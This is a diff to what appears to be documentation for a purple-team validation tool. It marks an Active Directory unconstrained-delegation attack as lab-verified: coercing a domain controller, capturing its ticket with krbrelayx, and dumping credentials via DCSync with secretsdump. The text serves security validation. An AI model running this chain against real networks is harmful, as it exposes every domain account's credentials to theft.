@@ -291,13 +291,13 @@ create one.
   ```
 - **Receipt:** `authn_success` as the impersonated principal.
 
-### UNCONSTRAINED-DELEG (class `delegation`, terminal `replication_dump`, non-mutating, **unverified**)
+### UNCONSTRAINED-DELEG (class `delegation`, terminal `replication_dump`, non-mutating, **verified recipe**)
 
 On a controlled unconstrained-delegation host, runs a TGT-capture listener, coerces
 a DC to authenticate, captures its machine-account ccache, and DCSyncs with it.
 
-- **Recipe:** `#66146 C5 UNCONSTRAINED-DELEG = start krbrelayx on controlled unconstrained host ; coerce <victim_dc> -> capture <DC>$.ccache ; secretsdump -k -no-pass DCSync (recipe-known, NOT lab-proven)`
-- **Prerequisites:** a controlled unconstrained-delegation account with an SPN matching the callback DNS name, its NT hash, and a coercible DC. The callback name must resolve to the listener IP. `krbrelayx` and `klist` must be installed in the execution environment. Read-only (DCSync is a read). `verified_recipe=False` — ships with UNVERIFIED markers.
+- **Recipe:** `#66146 C5 UNCONSTRAINED-DELEG = start krbrelayx with the controlled service key ; coerce <victim_dc> -> capture its TGT ; secretsdump -k -no-pass DCSync (live recipe verified)`
+- **Prerequisites:** a controlled unconstrained-delegation account with an SPN matching the callback DNS name, its NT hash, and a coercible DC. The callback name must resolve to the listener IP. `krbrelayx` and `klist` must be installed in the execution environment. Read-only (DCSync is a read). The [owned-lab live review](../reviews/IOC25-UNCONSTRAINED-DELEG-LIVE-30NOV2026.md) records the successful CLI proof and independent score.
 - **Run:** `--target` → `victim_dc`. Set `--user` and `--hash` to the controlled service account. Params: `victim_dc`, required `unconstrained_host` (SPN callback DNS name), optional `listener_host` (local bind IP; otherwise the route to the DC), `method` (`auto`/`petitpotam`/`printerbug`/`dfscoerce`).
   ```bash
   python -m purplesploit.validation.cli run UNCONSTRAINED-DELEG \
